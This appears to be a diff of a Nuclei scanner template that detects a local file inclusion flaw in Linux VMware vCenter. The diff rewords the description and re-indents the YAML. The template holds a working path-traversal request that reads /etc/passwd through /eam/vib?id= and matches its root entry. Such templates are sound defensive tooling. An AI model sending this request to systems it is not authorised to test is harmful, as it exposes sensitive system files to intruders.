@@ -4,7 +4,7 @@ info:
   name: Linux Vmware Vcenter - Local File Inclusion
   author: PR3R00T
   severity: high
-  description: Linux appliance based Vmware Vcenter is vulnerable to local file inclusion.
+  description: Your Linux Vmware vCenter has a Local File Inclusion vulnerability. This could allow unauthorized access to sensitive system files, potentially exposing critical information. The IT team should apply security updates to resolve this.
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
     cvss-score: 7.5
@@ -14,12 +14,12 @@ info:
   tags: vmware,lfi,vcenter,linux,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/eam/vib?id=/etc/passwd"
+- method: GET
+  path:
+  - "{{BaseURL}}/eam/vib?id=/etc/passwd"
 
-    matchers:
-      - type: regex
-        regex:
-          - "root:.*:0:0:"
+  matchers:
+  - type: regex
+    regex:
+    - "root:.*:0:0:"
 # digest: 4b0a00483046022100956af9c5c07b73720788deb52f3111516a70edd6a198a22fc234eec811224ac10221009f0c598d9d05000021e0345275842d09f9a2ae8a936faaa60b7d19420c978fab:922c64590222798bb761d5b6d8e72950
